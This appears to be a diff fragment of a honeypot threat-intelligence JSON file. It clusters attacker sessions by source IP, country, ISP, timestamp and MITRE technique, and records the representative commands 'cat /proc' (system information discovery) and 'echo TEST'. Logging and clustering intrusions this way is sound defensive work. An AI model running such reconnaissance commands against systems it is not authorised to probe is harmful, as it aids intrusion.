+          "src_ip": "77.239.124.208",
+          "country": "NL",
+          "isp": "ROCKET & MARINICA LTD",
+          "command_count": 1,
+          "timestamp": "2026-12-25T12:00:07.553757Z"
+        },
+        {
+          "session_id": "IR-8f50c3ab65f2",
+          "src_ip": "77.239.124.208",
+          "country": "NL",
+          "isp": "ROCKET & MARINICA LTD",
+          "command_count": 1,
+          "timestamp": "2026-12-25T14:00:01.024740Z"
         }
       ]
     },
     {
-      "cluster_id": "CLU-046",
+      "cluster_id": "CLU-039",
       "is_campaign": false,
       "campaign_name": null,
       "campaign_severity": null,
       "campaign_description": null,
       "matched_campaigns": [],
-      "session_count": 41,
+      "session_count": 6,
+      "unique_ips": [
+        "80.94.92.69",
+        "92.118.39.14",
+        "193.32.162.159"
+      ],
+      "unique_ip_count": 3,
+      "sequence_hash": "fad7fa7623f1e508",
+      "ttps": [
+        {
+          "id": "T1082",
+          "name": "System Information Discovery"
+        }
+      ],
+      "representative_commands": [
+        "cat /proc"
+      ],
+      "members": [
+        {
+          "session_id": "IR-9cf28889ee51",
+          "src_ip": "92.118.39.14",
+          "country": "RO",
+          "isp": "DMZHOST",
+          "command_count": 1,
+          "timestamp": "2026-12-25T13:19:41.479547Z"
+        },
+        {
+          "session_id": "IR-e7f1d61766ab",
+          "src_ip": "80.94.92.69",
+          "country": "RO",
+          "isp": "TECHOFF SRV LIMITED",
+          "command_count": 1,
+          "timestamp": "2026-12-25T14:08:17.250453Z"
+        },
+        {
+          "session_id": "IR-171f635781f6",
+          "src_ip": "193.32.162.159",
+          "country": "RO",
+          "isp": "UNMANAGED LTD",
+          "command_count": 1,
+          "timestamp": "2026-12-25T14:09:34.022450Z"
+        },
+        {
+          "session_id": "IR-33cb1ae328ff",
+          "src_ip": "92.118.39.14",
+          "country": "RO",
+          "isp": "DMZHOST",
+          "command_count": 1,
+          "timestamp": "2026-12-25T15:14:26.166188Z"
+        },
+        {
+          "session_id": "IR-fe66f112a41f",
+          "src_ip": "193.32.162.159",
+          "country": "RO",
+          "isp": "UNMANAGED LTD",
+          "command_count": 1,
+          "timestamp": "2026-12-25T16:51:37.771238Z"
+        }
+      ]
+    },
+    {
+      "cluster_id": "CLU-040",
+      "is_campaign": false,
+      "campaign_name": null,
+      "campaign_severity": null,
+      "campaign_description": null,
+      "matched_campaigns": [],
+      "session_count": 1,
+      "unique_ips": [
+        "172.93.103.48"
+      ],
+      "unique_ip_count": 1,
+      "sequence_hash": "d960c2eba2b5400c",
+      "ttps": [],
+      "representative_commands": [
+        "echo TEST"
+      ],
+      "members": [
+        {
+          "session_id": "IR-dc5166f4568d",
+          "src_ip": "172.93.103.48",
+          "country": "US",
+          "isp": "ReliableSite.Net LLC",
+          "command_count": 1,
+          "timestamp": "2026-12-25T14:10:59.328051Z"
+        }
+      ]
+    },
+    {
+      "cluster_id": "CLU-041",
+      "is_campaign": false,
+      "campaign_name": null,
+      "campaign_severity": null,
+      "campaign_description": null,
+      "matched_campaigns": [],
+      "session_count": 37,
       "unique_ips": [
         "193.47.62.153"
       ],
@@ -1743,12 +1662,20 @@
       ],
       "members": [
         {
-          "session_id": "IR-41390da10c32",
+          "session_id": "IR-d190d21b8daa",
           "src_ip": "193.47.62.153",
           "country": "NL",
           "isp": "BESTDC LIMITED",
           "command_count": 1,
-          "timestamp": "2026-12-25T00:01:13.283329Z"
+          "timestamp": "2026-12-25T14:51:06.538232Z"
+        },
+        {
+          "session_id": "IR-d144fe19e21b",
+          "src_ip": "193.47.62.153",
+          "country": "NL",
+          "isp": "BESTDC LIMITED",
+          "command_count": 1,
+          "timestamp": "2026-12-25T16:00:21.902802Z"
         }
       ]
     }
